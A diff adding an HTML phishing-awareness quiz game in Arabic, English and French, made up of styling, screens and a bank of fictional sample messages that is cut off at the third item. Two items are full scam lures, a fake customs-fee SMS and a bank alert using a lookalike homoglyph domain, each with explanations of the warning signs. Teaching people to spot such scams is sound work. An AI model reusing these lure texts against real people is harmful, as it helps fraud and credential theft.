+.s-post-note{padding:0 12px 10px;margin:0}
+.s-player{position:relative;aspect-ratio:16/9;overflow:hidden;background:#123}
+.s-chat .s-player{border-radius:12px;margin:2px 0 4px;width:250px;max-width:100%}
+.s-player.biz{background:linear-gradient(180deg,#30495e,#152534)}
+.s-player.biz::before{content:"";position:absolute;inset:0;background:repeating-linear-gradient(90deg,transparent 0 46px,rgba(255,255,255,.07) 47px 50px),linear-gradient(180deg,rgba(255,240,200,.18),transparent 60%)}
+.s-player.wedding{background:radial-gradient(circle at 20% 30%,rgba(255,220,140,.9) 0 3%,transparent 4%),radial-gradient(circle at 70% 20%,rgba(255,200,120,.8) 0 2.5%,transparent 3.5%),radial-gradient(circle at 85% 45%,rgba(255,230,160,.7) 0 3%,transparent 4%),radial-gradient(circle at 40% 15%,rgba(255,240,200,.8) 0 2%,transparent 3%),linear-gradient(180deg,#7a3a1c,#c9783a 60%,#5c2a12)}
+.s-player svg.ppl{position:absolute;bottom:0;left:50%;transform:translateX(-50%);height:82%;width:auto}
+.s-over{position:absolute;top:8px;inset-inline-start:10px;background:#ffcc00;color:#1a1300;font-weight:800;border-radius:8px;padding:0 10px;transform:rotate(-3deg)}
+.s-play{position:absolute;right:12px;top:12px;width:42px;height:42px;border-radius:50%;background:rgba(0,0,0,.5);display:grid;place-items:center;color:#fff;font-size:1.4rem;padding-left:4px}
+.s-subt{position:absolute;bottom:22px;left:6%;right:6%;text-align:center;color:#fff;background:rgba(0,0,0,.68);border-radius:8px;padding:3px 8px;font-size:.88rem;line-height:1.4}
+.s-ctrl{position:absolute;left:0;right:0;bottom:0;height:18px;display:flex;align-items:center;gap:8px;padding:0 8px;background:linear-gradient(transparent,rgba(0,0,0,.6));color:#fff;font-size:.7rem;direction:ltr}
+.s-ctrl i{flex:1;height:3px;background:rgba(255,255,255,.35);border-radius:3px;position:relative}
+.s-ctrl i::before{content:"";position:absolute;inset:0 70% 0 0;background:#ff3b30;border-radius:3px}
+.s-call{max-width:370px;margin:0 auto;border-radius:30px;padding:20px 16px 18px;color:#fff;text-align:center;background:linear-gradient(180deg,#16384f,#0a1b29);box-shadow:0 14px 28px rgba(3,30,55,.35)}
+.s-call-kind{font-size:.85rem;color:#a9c6d8}
+.s-call-av{width:86px;height:86px;margin:12px auto 8px;border-radius:50%;background:#2f5874;display:grid;place-items:center;font-size:2.4rem;animation:ringp 1.6s ease-out infinite}
+@keyframes ringp{0%{box-shadow:0 0 0 0 rgba(120,200,255,.5)}100%{box-shadow:0 0 0 22px rgba(120,200,255,0)}}
+.s-call-name{font-size:1.35rem;font-weight:800;line-height:1.2}
+.s-call-num{color:#a9c6d8;font-size:.95rem}
+.s-cam{position:relative;height:150px;margin:12px 0 4px;border-radius:16px;overflow:hidden;background:linear-gradient(180deg,#566b78,#25333d)}
+.s-cam svg{position:absolute;bottom:0;left:50%;transform:translateX(-50%);height:92%;width:auto;animation:glitch 2.8s steps(1) infinite}
+@keyframes glitch{0%,88%{transform:translateX(-50%);filter:none}90%{transform:translateX(-46%) skewX(8deg);filter:hue-rotate(60deg)}94%{transform:translateX(-53%);filter:blur(2px)}}
+.s-cam small{position:absolute;top:6px;inset-inline-start:8px;background:rgba(0,0,0,.5);border-radius:6px;padding:0 6px;font-size:.72rem}
+.s-call-btns{display:flex;justify-content:space-around;margin:14px 0 4px}
+.s-call-btns span{width:56px;height:56px;border-radius:50%;display:grid;place-items:center;font-size:1.5rem;background:#e5383b}
+.s-call-btns span+span{background:#25b35b}
+.s-trans{background:#fff;color:var(--ink);border-radius:16px;padding:10px 12px;text-align:start;margin-top:12px}
+.s-trans h5{margin:0 0 4px;font-size:.85rem;color:var(--muted)}
+.s-trans p{margin:0 0 6px}
+.s-trans b{color:#0b4f7e}
+.s-lock{max-width:370px;margin:0 auto;border-radius:30px;padding:16px 12px 20px;color:#fff;text-align:center;
+  background:radial-gradient(ellipse at 30% 10%,#2e7f8f,transparent 60%),radial-gradient(ellipse at 80% 90%,#1d4f7a,transparent 60%),#0d2438;box-shadow:0 14px 28px rgba(3,30,55,.35)}
+.s-lock-time{font-size:3.4rem;font-weight:700;line-height:1;margin-top:8px}
+.s-lock-date{font-size:.95rem;margin-bottom:16px;color:#d6ecf5}
+.s-note{position:relative;background:rgba(255,255,255,.9);color:var(--ink);border-radius:18px;padding:9px 12px;text-align:start;margin-bottom:10px}
+.s-note.stack{margin-bottom:20px;box-shadow:0 7px 0 -3px rgba(255,255,255,.6),0 14px 0 -7px rgba(255,255,255,.35)}
+.s-note-h{display:flex;align-items:center;gap:6px;font-size:.78rem;color:#52646f;font-weight:700}
+.s-note-h i{width:20px;height:20px;border-radius:6px;background:#1677b6;color:#fff;display:grid;place-items:center;font-style:normal;font-size:.7rem}
+.s-note-h span{margin-inline-start:auto;font-weight:500}
+.s-note b{display:block;line-height:1.3}
+.s-note p{margin:0;font-size:.92rem;line-height:1.4}
+.s-count{position:absolute;top:-8px;inset-inline-end:-6px;background:#e5383b;color:#fff;border-radius:99px;padding:0 8px;font-weight:800;font-size:.8rem}
+.s-cal{display:flex;gap:14px;background:#fff;border:1px solid #d9e3ea;border-radius:18px;padding:14px;box-shadow:0 10px 24px rgba(3,30,55,.18)}
+.s-cal-d{flex:none;width:74px;border-radius:14px;overflow:hidden;text-align:center;box-shadow:0 0 0 1px #e2e8ec;align-self:flex-start}
+.s-cal-d small{display:block;background:#e5383b;color:#fff;font-weight:800;font-size:.8rem;padding:2px 0}
+.s-cal-d b{display:block;font-size:2rem;line-height:1.4}
+.s-cal h4{margin:0 0 4px;font-size:1.15rem}
+.s-cal p{margin:0 0 2px;font-size:.95rem}
+.s-cal .s-btns{justify-content:flex-start;margin-top:8px}
+.s-doc{background:#fff;border-radius:10px;overflow:hidden;width:250px;max-width:100%;box-shadow:0 2px 6px rgba(0,0,0,.18);margin:2px 0 4px}
+.s-rc-top{background:#0f9d6b;color:#fff;padding:6px 10px;font-weight:800;font-size:.85rem;display:flex;justify-content:space-between}
+.s-rc-ok{text-align:center;padding:10px 8px 4px}
+.s-rc-ok i{display:grid;place-items:center;width:44px;height:44px;margin:0 auto 4px;border-radius:50%;background:#16b374;color:#fff;font-style:normal;font-size:1.4rem}
+.s-rc-amt{direction:ltr;font-size:1.5rem;font-weight:800;text-align:center;margin-bottom:6px}
+.s-rows{margin:0;padding:0 10px 10px;font-size:.82rem}
+.s-rows div{display:flex;justify-content:space-between;gap:8px;border-top:1px dashed #dde5ea;padding:3px 0}
+.s-rows dt{color:var(--muted)}
+.s-rows dd{margin:0;font-weight:700}
+.s-tbl{width:100%;border-collapse:collapse;font-size:.8rem}
+.s-tbl th{background:#0b4f7e;color:#fff;padding:4px}
+.s-tbl td{border:1px solid #dbe4ea;padding:3px 4px;text-align:center}
+.s-doc h6{margin:0;padding:6px 8px;font-size:.85rem;text-align:center;background:#f3f6f8}
+
+@media (max-width:520px){
+  body{font-size:16px}
+  .answers{gap:8px}
+  .btn.big{font-size:1.15rem;min-height:58px;padding:8px 10px}
+  .stage{padding:10px 4px}
+  .s-phone,.s-call,.s-lock{border-width:5px}
+  .brand span{font-size:.95rem}
+}
+@media (prefers-reduced-motion:reduce){
+  *,*::before,*::after{animation-duration:.01ms!important;animation-iteration-count:1!important;animation-delay:0s!important;transition-duration:.01ms!important}
+  .rays i{opacity:.35}
+}
+</style>
+</head>
+<body>
+<div class="sea" aria-hidden="true">
+  <div class="surface"></div>
+  <div class="rays" id="rays"></div>
+  <svg class="ridge back" viewBox="0 0 1440 340" preserveAspectRatio="xMidYMax slice">
+    <path d="M0 210 C120 170 220 190 330 160 C450 128 560 182 690 150 C820 118 930 170 1060 140 C1190 110 1320 160 1440 130 V340 H0Z" fill="#0b4a73" opacity=".7"/>
+    <path d="M0 260 C160 230 260 250 400 228 C540 206 640 246 780 226 C930 204 1040 240 1180 220 C1300 204 1380 226 1440 214 V340 H0Z" fill="#0c5880" opacity=".75"/>
+  </svg>
+  <div class="layer far" id="fishFar"></div>
+  <div class="weeds back" id="weedsBack"></div>
+  <div class="haze"></div>
+  <div class="layer mid" id="fishMid"></div>
+  <svg class="bed" viewBox="0 0 1440 260" preserveAspectRatio="xMidYMax slice">
+    <defs>
+      <linearGradient id="gSand" x1="0" y1="0" x2="0" y2="1"><stop offset="0" stop-color="#b9b48a"/><stop offset=".45" stop-color="#9a9474"/><stop offset="1" stop-color="#5f6a5f"/></linearGradient>
+      <linearGradient id="gSand2" x1="0" y1="0" x2="0" y2="1"><stop offset="0" stop-color="#7f8f80"/><stop offset="1" stop-color="#4f6066"/></linearGradient>
+      <radialGradient id="gRock" cx=".35" cy=".3" r=".8"><stop offset="0" stop-color="#7d8f96"/><stop offset=".6" stop-color="#46585f"/><stop offset="1" stop-color="#26343a"/></radialGradient>
+      <linearGradient id="gCoralA" x1="0" y1="1" x2="0" y2="0"><stop offset="0" stop-color="#b1384a"/><stop offset="1" stop-color="#ff8a7a"/></linearGradient>
+      <linearGradient id="gCoralB" x1="0" y1="1" x2="0" y2="0"><stop offset="0" stop-color="#c46a12"/><stop offset="1" stop-color="#ffc061"/></linearGradient>
+      <radialGradient id="gBrain" cx=".4" cy=".35" r=".7"><stop offset="0" stop-color="#e6c27a"/><stop offset="1" stop-color="#8f6a35"/></radialGradient>
+      <pattern id="pBrain" width="14" height="10" patternUnits="userSpaceOnUse"><path d="M0 5 Q3.5 0 7 5 T14 5" fill="none" stroke="#6e4f24" stroke-width="1.4" opacity=".55"/></pattern>
+    </defs>
+    <path d="M0 120 C180 96 320 118 470 104 C640 88 760 122 930 108 C1100 94 1260 116 1440 100 V260 H0Z" fill="url(#gSand2)"/>
+    <ellipse cx="180" cy="148" rx="120" ry="58" fill="url(#gRock)"/>
+    <ellipse cx="250" cy="160" rx="70" ry="36" fill="url(#gRock)"/>
+    <ellipse cx="1250" cy="140" rx="140" ry="64" fill="url(#gRock)"/>
+    <ellipse cx="760" cy="150" rx="60" ry="26" fill="url(#gRock)" opacity=".9"/>
+    <g stroke="url(#gCoralA)" stroke-width="11" stroke-linecap="round" fill="none">
+      <path d="M560 200 C560 170 548 150 530 128 M560 172 C574 150 590 140 596 116 M552 150 C540 136 526 130 512 112 M588 134 C600 126 610 112 612 98"/>
+      <path d="M1040 196 C1040 160 1030 140 1012 116 M1040 160 C1056 138 1070 126 1076 100 M1022 132 C1008 120 1000 104 996 88"/>
+    </g>
+    <g stroke="url(#gCoralB)" stroke-width="8" stroke-linecap="round" fill="none">
+      <path d="M380 196 C380 168 372 150 360 136 M380 170 C392 152 404 144 410 126 M366 146 C356 138 350 126 348 112"/>
+      <path d="M880 200 C880 172 890 152 904 138 M880 176 C868 160 856 152 850 134"/>
+    </g>
+    <g stroke="#c2405a" stroke-width="2.2" stroke-linecap="round" opacity=".85">
+      <path d="M1170 196 L1120 110 M1170 196 L1140 100 M1170 196 L1162 96 M1170 196 L1186 98 M1170 196 L1208 106 M1170 196 L1226 124 M1170 196 L1104 130"/>
+    </g>
+    <ellipse cx="700" cy="196" rx="46" ry="30" fill="url(#gBrain)"/>
+    <ellipse cx="700" cy="196" rx="46" ry="30" fill="url(#pBrain)"/>
+    <path d="M0 176 C200 160 360 180 540 170 C720 160 900 184 1080 172 C1240 162 1340 176 1440 168 V260 H0Z" fill="url(#gSand)"/>
+    <g fill="#e2793a"><path d="M470 214 l6 -14 l6 14 l14 2 l-11 8 l4 14 l-13 -8 l-13 8 l4 -14 l-11 -8z"/></g>
+    <g fill="#e9dcc0" opacity=".9"><path d="M960 222 q10 -16 20 0 z"/><path d="M300 232 q8 -12 16 0 z"/></g>
+  </svg>
+  <div class="caustics">
+    <svg preserveAspectRatio="none" viewBox="0 0 1600 300"><rect width="1600" height="300" filter="url(#fCaustic)"/></svg>
+    <svg preserveAspectRatio="none" viewBox="0 0 1600 300"><rect width="1600" height="300" filter="url(#fCaustic2)"/></svg>
+  </div>
+  <div class="weeds front" id="weedsFront"></div>
+  <div class="snow" id="snow"></div>
+  <div class="bubbles" id="bubbles"></div>
+  <div class="vignette"></div>
+</div>
+
+<svg width="0" height="0" style="position:absolute" aria-hidden="true">
+  <defs>
+    <filter id="fCaustic" x="0" y="0" width="100%" height="100%">
+      <feTurbulence type="turbulence" baseFrequency="0.012 0.03" numOctaves="2" seed="3"/>
+      <feColorMatrix type="matrix" values="0 0 0 0 1  0 0 0 0 1  0 0 0 0 .92  -7 0 0 0 1.25"/>
+      <feGaussianBlur stdDeviation=".7"/>
+    </filter>
+    <filter id="fCaustic2" x="0" y="0" width="100%" height="100%">
+      <feTurbulence type="turbulence" baseFrequency="0.017 0.04" numOctaves="2" seed="9"/>
+      <feColorMatrix type="matrix" values="0 0 0 0 .85  0 0 0 0 1  0 0 0 0 1  -8 0 0 0 1.2"/>
+      <feGaussianBlur stdDeviation="1"/>
+    </filter>
+    <linearGradient id="gOrange" x1="0" y1="0" x2="0" y2="1"><stop offset="0" stop-color="#f0611d"/><stop offset=".5" stop-color="#ff9b3d"/><stop offset="1" stop-color="#ffe0a6"/></linearGradient>
+    <linearGradient id="gBlue" x1="0" y1="0" x2="0" y2="1"><stop offset="0" stop-color="#1747b8"/><stop offset=".55" stop-color="#2d97e6"/><stop offset="1" stop-color="#c4ecff"/></linearGradient>
+    <linearGradient id="gYellow" x1="0" y1="0" x2="0" y2="1"><stop offset="0" stop-color="#d69100"/><stop offset=".5" stop-color="#ffd12e"/><stop offset="1" stop-color="#fff3b8"/></linearGradient>
+    <linearGradient id="gCoral" x1="0" y1="0" x2="0" y2="1"><stop offset="0" stop-color="#b8261f"/><stop offset=".55" stop-color="#ef5a41"/><stop offset="1" stop-color="#ffcab4"/></linearGradient>
+    <linearGradient id="gSilver" x1="0" y1="0" x2="0" y2="1"><stop offset="0" stop-color="#3f6276"/><stop offset=".5" stop-color="#a5c2cf"/><stop offset="1" stop-color="#f2f9fb"/></linearGradient>
+    <linearGradient id="gTeal" x1="0" y1="0" x2="0" y2="1"><stop offset="0" stop-color="#0d6c66"/><stop offset=".5" stop-color="#29b3a1"/><stop offset="1" stop-color="#d4fff4"/></linearGradient>
+    <pattern id="pScales" width="8" height="6" patternUnits="userSpaceOnUse"><path d="M0 6 A4 4 0 0 1 8 6 M-4 3 A4 4 0 0 1 4 3 M4 3 A4 4 0 0 1 12 3" fill="none" stroke="#fff" stroke-width=".7"/></pattern>
+    <linearGradient id="gW1" x1="0" y1="1" x2="0" y2="0"><stop offset="0" stop-color="#0b3f2b"/><stop offset=".5" stop-color="#2f8f55"/><stop offset="1" stop-color="#9ee08a"/></linearGradient>
+    <linearGradient id="gW2" x1="0" y1="1" x2="0" y2="0"><stop offset="0" stop-color="#3b4a12"/><stop offset=".55" stop-color="#86a234"/><stop offset="1" stop-color="#d8e77c"/></linearGradient>
+    <linearGradient id="gW3" x1="0" y1="1" x2="0" y2="0"><stop offset="0" stop-color="#4c1520"/><stop offset=".55" stop-color="#a5384a"/><stop offset="1" stop-color="#f08a7a"/></linearGradient>
+    <linearGradient id="gW4" x1="0" y1="1" x2="0" y2="0"><stop offset="0" stop-color="#083f3c"/><stop offset=".5" stop-color="#22816f"/><stop offset="1" stop-color="#86dcbc"/></linearGradient>
+    <linearGradient id="gHook" x1="0" y1="0" x2="1" y2="0"><stop offset="0" stop-color="#8e9aa4"/><stop offset=".5" stop-color="#f2f6f8"/><stop offset="1" stop-color="#6c7a85"/></linearGradient>
+    <linearGradient id="gRing" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#2fd0c3"/><stop offset="1" stop-color="#1677b6"/></linearGradient>
+  </defs>
+</svg>
+
+<template id="tplFish"><svg class="fish" viewBox="0 0 122 64" aria-hidden="true">
+  <g class="tail"><path class="fin" fill-opacity=".72" d="M31 32 C20 20 10 9 2 6 C6 17 9 26 9 32 C9 38 6 47 2 58 C10 55 20 44 31 32Z"/><path d="M28 32 L6 12 M28 32 L5 32 M28 32 L6 52" stroke="#fff" stroke-opacity=".35" stroke-width=".8" fill="none"/></g>
+  <path class="fin" fill-opacity=".62" d="M48 14 C56 1 78 0 90 11 C78 11 64 13 54 18Z"/>
+  <path class="fin" fill-opacity=".62" d="M58 51 C64 62 77 62 83 53 C75 54 66 53 58 49Z"/>
+  <path class="body" fill="url(#gOrange)" d="M24 32 C34 13 60 6 84 10 C104 13 117 23 119 32 C117 42 104 51 84 54 C60 58 34 51 24 32Z"/>
+  <path fill="url(#pScales)" opacity=".28" d="M30 32 C38 17 60 10 84 13 C96 15 104 22 106 32 C104 42 96 49 84 51 C60 54 38 47 30 32Z"/>
+  <path class="stripe" fill="#fff" fill-opacity=".85" d="M72 9.5 C65 23 65 41 72 54.5 L80 54 C73 41 73 23 80 10Z"/>
+  <path fill="#000" fill-opacity=".16" d="M28 29 C38 13 66 6 100 15 C78 11 50 14 28 29Z"/>
+  <path fill="#fff" fill-opacity=".35" d="M34 37 C50 50 86 54 110 40 C98 51 70 57 50 51 C42 47 37 42 34 37Z"/>
+  <path d="M93 18 C87 26 87 39 93 47" stroke="#000" stroke-opacity=".22" stroke-width="2" fill="none" stroke-linecap="round"/>
+  <path class="fin pfin" fill-opacity=".7" d="M89 38 C81 42 75 50 73 56 C81 54 89 48 93 42Z"/>
+  <circle cx="103" cy="26" r="6.5" fill="#fff"/><circle cx="104.5" cy="26.5" r="3.8" fill="#0f1d27"/><circle cx="106" cy="24.8" r="1.4" fill="#fff"/>
+  <path class="mouth" d="M113 37 q3 2.6 6 -.5" stroke="#5a1d0a" stroke-width="1.6" fill="none" stroke-linecap="round"/>
+  <path class="frown" d="M113 39 q3 -2.6 6 .5" stroke="#5a1d0a" stroke-width="1.6" fill="none" stroke-linecap="round"/>
+  <path class="tear" d="M101 33 q-2 4 0 6 q2 -2 0 -6z" fill="#7fd6ff" stroke="#3aa0d8" stroke-width=".6"/>
+</svg></template>
+
+<template id="tplRig"><div class="rig"><i class="ln"></i><svg viewBox="0 0 24 34" aria-hidden="true"><rect x="2" y="17" width="14" height="10" rx="1.5" fill="#fff" stroke="#c0392b" stroke-width="1.2" transform="rotate(-12 9 22)"/><path d="M2.6 18.4 L9 23 L15.6 15.6" fill="none" stroke="#c0392b" stroke-width="1.1" transform="rotate(-12 9 22)"/><path d="M12 0 V14 C12 24 21 26 22 18 L19 20" fill="none" stroke="url(#gHook)" stroke-width="2.6" stroke-linecap="round"/></svg></div></template>
+
+<header class="top">
+  <div class="brand" id="brand"><span data-i="title">احتيال أم حقيقية؟</span></div>
+  <label class="lang"><span aria-hidden="true">🌐</span><span class="sr" data-i="langLabel">اللغة</span>
+    <select id="langSel"><option value="ar">العربية</option><option value="en">English</option><option value="fr">Français</option></select>
+  </label>
+</header>
+
+<main id="app">
+  <section id="scrStart">
+    <div class="card hero">
+      <div class="hero-art" id="heroArt"></div>
+      <h1 data-i="title">احتيال أم حقيقية؟</h1>
+      <p class="lead" data-i="tagline">رسائل كما تصلك في الواقع. احكم عليها، ثم تعلّم كيف تكشف الخدعة قبل أن تعلق في الصنّارة.</p>
+      <h2 data-i="goldenTitle">ثلاثة أسئلة ذهبية قبل أي ضغطة</h2>
+      <ul class="golden">
+        <li><span class="ic">👤</span><b data-i="g1">من أرسلها فعلًا؟</b><small data-i="g1d">الاسم الظاهر سهل التزوير: افحص العنوان والرقم والنطاق.</small></li>
+        <li><span class="ic">🎯</span><b data-i="g2">ماذا تطلب مني؟</b><small data-i="g2d">رمز، كلمة سر، مال، ضغطة على رابط أو تثبيت شيء؟</small></li>
+        <li><span class="ic">⏰</span><b data-i="g3">لماذا الاستعجال؟</b><small data-i="g3d">الخوف والمهلة القصيرة صُمّما لمنعك من التفكير.</small></li>
+      </ul>
+      <p class="tip">🔍 <span data-i="tip">استعمل أزرار «افحص» قبل أن تحكم: تكشف المرسل الحقيقي ووجهة الرابط ومحتوى رمز QR والاسم الكامل للملف.</span></p>
+      <form id="startForm" novalidate>
+        <label for="pseudo" data-i="nameLabel">اسمك في الترتيب</label>
+        <input id="pseudo" class="name" maxlength="20" autocomplete="nickname" data-ip="namePh" placeholder="مثلًا: مريم">
+        <p class="err" id="nameErr" role="alert"></p>
+        <button class="btn big go" type="submit" id="bStart" data-i="start">🎣 ابدأ اللعب</button>
+      </form>
+      <p class="meta" data-i="meta">20 رسالة · من الأسهل إلى الأخبث · بالعربية والإنجليزية والفرنسية</p>
+      <p class="mode" id="modeNote"></p>
+    </div>
+    <div class="card">
+      <h2 data-i="top10">🏆 أفضل 10 لاعبين</h2>
+      <ol class="board" id="boardStart"></ol>
+    </div>
+  </section>
+
+  <section id="scrGame" hidden>
+    <div class="card hud">
+      <div class="hud-row"><span class="qn" id="qNum"></span><span class="pill" id="qScore">⭐ 0</span><span class="pill fire" id="qStreak">🔥 0</span></div>
+      <div class="bar"><i id="qBar"></i></div>
+    </div>
+    <article class="card">
+      <div class="qhead"><span class="chip" id="qType"></span><span class="lvl" id="qLvl"></span></div>
+      <p class="ctx"><span aria-hidden="true">🧭</span><span id="qCtx"></span></p>
+      <div class="stage"><div id="scene"></div><div class="stamp" id="stamp" hidden></div></div>
+      <div class="inspect" id="inspect"></div>
+      <div class="pond" id="pond"><div class="mfish" id="mfish"></div><p class="pond-txt" id="pondTxt"></p></div>
+      <div class="answers" id="answers">
+        <button class="btn big phish" type="button" id="bPhish" data-i="phishBtn">🎣 احتيال</button>
+        <button class="btn big legit" type="button" id="bLegit" data-i="legitBtn">✅ حقيقية</button>
+      </div>
+      <div class="feedback" id="fb" hidden>
+        <h3 id="fbTitle"></h3>
+        <p id="fbExp"></p>
+        <ul class="indices" id="fbInd"></ul>
+        <button class="btn big go" type="button" id="bNext"></button>
+      </div>
+    </article>
+  </section>
+
+  <section id="scrEnd" hidden>
+    <div class="card end">
+      <h2 data-i="endTitle">انتهت الجولة!</h2>
+      <div class="ring"><svg viewBox="0 0 120 120"><circle class="track" cx="60" cy="60" r="52"/><circle class="val" id="ringVal" cx="60" cy="60" r="52"/></svg>
+        <div class="ring-txt"><b id="ringPct">0%</b><small id="ringSub"></small></div></div>
+      <div class="stars" id="stars"><span>★</span><span>★</span><span>★</span></div>
+      <p class="points" id="endPoints"></p>
+      <div class="tiles">
+        <div class="tile bad"><b id="tTrusted">0</b><span data-i="trusted">احتيالات صدّقتها</span></div>
+        <div class="tile warn"><b id="tDoubted">0</b><span data-i="doubted">رسائل حقيقية شككت فيها</span></div>
+      </div>
+      <div class="fooled"><b data-i="fooledBy">🧠 أنواع الرسائل التي خدعتك</b><div class="chips" id="fooledChips"></div></div>
+      <p class="advice" id="advice"></p>
+      <button class="btn big go" type="button" id="bReplay" data-i="replay">🔁 العب مرة أخرى</button>
+    </div>
+    <div class="card">
+      <h2 data-i="top10">🏆 أفضل 10 لاعبين</h2>
+      <ol class="board" id="boardEnd"></ol>
+    </div>
+  </section>
+  <p class="foot" data-i="foot">كل الأسماء والشركات والأرقام والروابط في هذه اللعبة خيالية، والروابط نص لا يمكن الضغط عليه.</p>
+</main>
+<div class="toast" id="toast" role="status" hidden></div>
+
+<script type="application/json" id="banque">[
+{"id":"p01","type":"sms","difficulty":1,"answer":"phish",
+ "context":{"ar":"لم تطلب أي طرد مؤخرًا.","en":"You haven't ordered any parcel recently.","fr":"Vous n'avez commandé aucun colis récemment."},
+ "scene":{"kind":"sms","sender":"SahelPost","time":"09:14","msgs":[{"t":{"ar":"SahelPost: طردك رقم MR48213 محجوز في الجمارك. ادفع 35 MRU رسوم تخليص خلال 24 ساعة وإلا سيُعاد إلى المرسل: sahelpost-mr.delivery-fees.top","en":"SahelPost: your parcel MR48213 is held at customs. Pay a 35 MRU clearance fee within 24 hours or it will be returned to sender: sahelpost-mr.delivery-fees.top","fr":"SahelPost : votre colis MR48213 est retenu en douane. Payez 35 MRU de frais de dédouanement sous 24 heures, sinon il sera renvoyé : sahelpost-mr.delivery-fees.top"}}],
+  "inspect":[{"k":{"ar":"المرسل الحقيقي","en":"Real sender","fr":"Expéditeur réel"},"v":{"ar":"الرقم +44 7700 900312: رقم أجنبي عادي، و«SahelPost» مجرد اسم مكتوب.","en":"The number +44 7700 900312: an ordinary foreign number, and “SahelPost” is just a typed name.","fr":"Le numéro +44 7700 900312 : un numéro étranger ordinaire, « SahelPost » n'est qu'un nom affiché."}},
+   {"k":{"ar":"وجهة الرابط","en":"Where the link goes","fr":"Destination du lien"},"v":{"ar":"النطاق الحقيقي هو delivery-fees.top (سُجّل قبل 3 أيام)، و«sahelpost-mr» مجرد بادئة.","en":"The real domain is delivery-fees.top (registered 3 days ago); “sahelpost-mr” is just a prefix.","fr":"Le vrai domaine est delivery-fees.top (créé il y a 3 jours) ; « sahelpost-mr » n'est qu'un préfixe."}}]},
+ "explanation":{"ar":"رسالة «رسوم جمارك» كلاسيكية: مبلغ صغير حتى لا تتردد، ومهلة قصيرة، ورابط إلى صفحة دفع مزيفة تسرق بيانات بطاقتك. الجزء الذي يحدد صاحب الموقع هو ما قبل اللاحقة مباشرة: delivery-fees.top.","en":"A classic “customs fee” scam: a small amount so you don't hesitate, a short deadline, and a link to a fake payment page that steals your card details. What identifies the site's owner is the part right before the ending: delivery-fees.top.","fr":"Arnaque classique aux « frais de douane » : un petit montant pour que vous n'hésitiez pas, un délai court et un lien vers une fausse page de paiement qui vole votre carte. Ce qui identifie le propriétaire du site, c'est la partie juste avant l'extension : delivery-fees.top."},
+ "indices":[{"ar":"لم تطلب أي طرد، فلا شيء يمكن حجزه.","en":"You ordered nothing, so nothing can be held.","fr":"Vous n'avez rien commandé, rien ne peut être retenu."},{"ar":"الرابط ينتهي بـ delivery-fees.top وليس بنطاق SahelPost.","en":"The link ends in delivery-fees.top, not a SahelPost domain.","fr":"Le lien se termine par delivery-fees.top, pas par un domaine de SahelPost."},{"ar":"مبلغ صغير ومهلة 24 ساعة لدفعك إلى التسرع.","en":"A small fee and a 24-hour deadline to rush you.","fr":"Un petit montant et un délai de 24 heures pour vous presser."}]},
+{"id":"p02","type":"email","difficulty":2,"answer":"phish",
+ "context":{"ar":"لديك حساب في بنك الواحة، وموقعه الرسمي oasisbank.mr.","en":"You have an account at Oasis Bank, whose official site is oasisbank.mr.","fr":"Vous avez un compte à la Banque Oasis, dont le site officiel est oasisbank.mr."},
+ "scene":{"kind":"email","fromName":{"ar":"بنك الواحة","en":"Oasis Bank","fr":"Banque Oasis"},"fromAddr":"securite@oasisbɑnk.mr","time":"07:52",
+  "subject":{"ar":"تنبيه أمني: محاولة دخول من جهاز جديد","en":"Security alert: sign-in attempt from a new device","fr":"Alerte sécurité : tentative de connexion depuis un nouvel appareil"},
+  "body":{"ar":"عميلنا العزيز،\nرصدنا محاولة دخول إلى حسابك من جهاز جديد في مدينة أخرى. إن لم تكن أنت، أكّد هويتك خلال 12 ساعة، وإلا سيُجمَّد حسابك مؤقتًا.","en":"Dear customer,\nWe detected a sign-in attempt to your account from a new device in another city. If this wasn't you, confirm your identity within 12 hours or your account will be temporarily frozen.","fr":"Cher client,\nNous avons détecté une tentative de connexion à votre compte depuis un nouvel appareil dans une autre ville. Si ce n'était pas vous, confirmez votre identité sous 12 heures, sinon votre compte sera gelé temporairement."},
+  "btn":{"ar":"تأكيد هويتي","en":"Confirm my identity","fr":"Confirmer mon identité"},
+  "inspect":[{"k":{"ar":"فحص النطاق (Punycode)","en":"Check the domain (Punycode)","fr":"Vérifier le domaine (Punycode)"},"v":"xn--oasisbnk-0od.mr"},
+   {"k":{"ar":"وجهة الزر","en":"Where the button goes","fr":"Destination du bouton"},"v":{"ar":"https://oasisbɑnk.mr/verify — الحرف «ɑ» حرف لاتيني مختلف يشبه a.","en":"https://oasisbɑnk.mr/verify — the “ɑ” is a different Latin letter that looks like a.","fr":"https://oasisbɑnk.mr/verify — le « ɑ » est une autre lettre latine qui ressemble à a."}}]},
+ "explanation":{"ar":"النطاق يبدو oasisbank.mr، لكن فيه حرف «ɑ» مختلف يشبه a. صيغة Punycode تكشف الحقيقة: xn--oasisbnk-0od.mr، أي موقع آخر تمامًا اشتراه المحتال. والبنك الحقيقي لا يهددك بالتجميد ولا يطلب التأكيد عبر زر في بريد.","en":"The domain looks like oasisbank.mr, but it contains a different letter “ɑ” that looks like a. The Punycode form reveals the truth: xn--oasisbnk-0od.mr, a completely different site the scammer bought. A real bank doesn't threaten to freeze you or ask you to confirm through an email button.","fr":"Le domaine ressemble à oasisbank.mr, mais il contient une autre lettre « ɑ » qui imite le a. La forme Punycode révèle la vérité : xn--oasisbnk-0od.mr, un tout autre site acheté par l'escroc. Une vraie banque ne menace pas de geler votre compte et ne demande pas de confirmer via un bouton dans un e-mail."},
+ "indices":[{"ar":"حرف شبيه في النطاق: oasisbɑnk بدل oasisbank.","en":"A lookalike letter in the domain: oasisbɑnk instead of oasisbank.","fr":"Une lettre sosie dans le domaine : oasisbɑnk au lieu de oasisbank."},{"ar":"تهديد بتجميد الحساب ومهلة 12 ساعة.","en":"A threat to freeze the account and a 12-hour deadline.","fr":"Menace de gel du compte et délai de 12 heures."},{"ar":"زر «تأكيد الهوية» يقود إلى صفحة لإدخال كلمة السر.","en":"The “confirm identity” button leads to a password page.","fr":"Le bouton « confirmer l'identité » mène à une page de mot de passe."}]},
+{"id":"p03","type":"link","difficulty":2,"answer":"phish",
+ "context":{"ar":"لديك بطاقة بنكية من بنك الواحة.","en":"You have a bank card from Oasis Bank.","fr":"Vous avez une carte bancaire de la Banque Oasis."},
